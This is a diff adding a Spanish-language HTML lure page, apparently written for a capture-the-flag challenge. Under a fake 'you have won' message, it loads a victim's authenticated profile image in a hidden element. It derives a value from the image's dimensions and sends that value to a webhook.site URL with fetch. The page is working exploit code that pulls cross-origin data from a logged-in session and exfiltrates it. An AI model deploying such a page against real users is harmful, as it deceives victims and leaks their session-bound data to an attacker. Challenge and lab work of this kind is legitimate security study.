@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>¡Has Ganado, Pepe!</title>
+</head>
+<body>
+    <h1>¡Felicidades, Pepe! Espera un momento mientras cargamos tu premio...</h1>
+
+    <img id="pepeImg" src="https://[Dominio del Desafío]/user/profile/image" style="display:none;"/>
+
+    <script>
+        // ¡REEMPLAZA ESTO CON TU URL REAL DE WEBHOOK.SITE!
+        const WEBHOOK_URL = 'https://tudominio.webhook.site/';
+        const imageElement = document.getElementById('pepeImg');
+
+        imageElement.onload = function() {
+            // 2. La imagen se cargó (el ataque CSRF fue exitoso y Pepe está autenticado)
+            
+            const width = imageElement.naturalWidth;
+            const height = imageElement.naturalHeight;
+            
+            // 3. Calcular el nivel de Pepe
+            const nivelDePepe = width * height;
+            
+            // 4. Exfiltración: Enviar el dato a tu webhook.site
+            const exfiltracionURL = `${WEBHOOK_URL}?nivel_pepe=${nivelDePepe}`;
+            
+            fetch(exfiltracionURL, {
+                method: 'GET',
+                mode: 'no-cors' 
+            })
+            .then(() => {
+                console.log(`Nivel de Pepe exfiltrado: ${nivelDePepe}`);
+            })
+            .catch(error => {
+                console.error("Error al exfiltrar.");
+            });
+        };
+
+        imageElement.onerror = function() {
+            console.error("Fallo la carga de la imagen (Pepe no estaba autenticado o el endpoint es incorrecto).");
+        };
+    </script>
+</body>
+</html>
